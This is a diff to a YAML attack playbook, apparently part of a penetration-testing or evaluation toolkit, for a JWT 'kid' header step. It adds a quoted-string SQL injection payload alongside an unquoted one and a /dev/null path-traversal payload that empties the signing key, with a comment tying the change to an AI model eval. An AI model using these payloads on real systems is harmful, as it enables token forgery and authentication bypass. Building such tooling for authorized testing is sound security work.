@@ -57,8 +57,12 @@ steps:
       attacker-known secret, or a traversal to a predictable file like /dev/null.
     impact: noisy
     consumes: [kid_value, known_secret]
+    # Revised 2026-12-06 after the Sonnet 5.5 eval (packages/eval/RESULTS.md, round 2):
+    # added the quoted-string variant. The unquoted form only fits a numeric/unquoted
+    # `WHERE kid = <kid>`; most lookups quote the value (`WHERE kid = '<kid>'`).
     payloads:
-      - 'kid = 0 UNION SELECT "{{known_secret}}" -- -'
+      - "kid = x' UNION SELECT '{{known_secret}}'-- -   (quoted-string lookup: WHERE kid = '<kid>')"
+      - 'kid = 0 UNION SELECT "{{known_secret}}" -- -   (unquoted/numeric lookup: WHERE kid = <kid>)'
       - 'kid = ../../../../../../dev/null   (coerces the key to empty; sign with "")'
     success_indicators:
       - kind: http
